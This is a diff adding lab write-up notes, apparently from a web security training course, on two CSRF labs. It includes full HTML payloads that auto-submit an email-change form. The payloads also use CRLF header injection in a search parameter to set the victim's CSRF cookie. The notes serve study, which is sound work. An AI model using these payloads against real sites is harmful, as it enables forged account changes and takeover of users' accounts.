@@ -75,3 +75,58 @@ document.forms[0].submit();
 </script>
 ```
  
+## Lab: CSRF token is tied to a non-session cookie
+
+CSRF cookie :: it is a cookie and server uses that cookie to validate the csrf token from the request it received.
+
+<img width="977" height="205" alt="Screenshot 2026-12-03 at 18 13 45" src="https://github.com/user-attachments/assets/bd757108-56d3-4d88-bc7e-0b7020691dd9" />
+
+in the image, the framework users two cookies one is session that validates the user and the other is csrfkey cookie. 
+the vulnerability :: if the attacker can write that csrfkey cookie then this mechanism is compromised. just like prev level along with the csrf token attacker will write the csrf cookie of a valid session that he created by logging in his machine.
+
+<img width="1023" height="180" alt="Screenshot 2026-12-03 at 18 29 25" src="https://github.com/user-attachments/assets/5768eccc-ca43-460d-b1d9-44543c42358b" />
+
+
+we have search parameter that controls the set cookie function which can be used to write the cookie value.
+csrfkey cookie value is changed using that parameter and the csrf token is normally passed in the html form that is making the request.
+
+Payload ::
+```
+<html>
+  <body>
+    <form action="https://0a04005304b5334a80945d950019009c.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="anath@gmail.com">
+      <input type="hidden" name="csrf" value="kVgbNtgEUP7RHRZ8EIOQ4071oPLFwd5q">
+    </form>
+    <img
+      src="https://0a04005304b5334a80945d950019009c.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrfKey=smp4Xg9TpEA631Jhki1S2eF5rikvOerL%3b%20SameSite=None"
+      onerror="document.forms[0].submit()">
+  </body>
+</html>
+```
+
+
+## Lab: CSRF token is simply duplicated in a cookie
+
+
+csrf in cookie and csrf token will be same. instead of having two different values in cookie n token it will keep both same and compare
+them at the server.
+
+the attacker need to keep both same. in this particular it is not even checking weather that csrf is a valid one or not it is directly
+checking weather both are same.
+
+```
+<html>
+  <body>
+    <form action="https://0a0d00e4043092fd80ca35b50065008b.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="dvfefdvefath@gmail.com">
+      <input type="hidden" name="csrf" value="p9QyNw9CFsSMyhpg2V5PLQ4JkdiNROTd">
+    </form>
+    <img
+      src="https://0a0d00e4043092fd80ca35b50065008b.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrf=p9QyNw9CFsSMyhpg2V5PLQ4JkdiNROTd%3b%20SameSite=None"
+      onerror="document.forms[0].submit()">
+  </body>
+</html>
+```
+
+
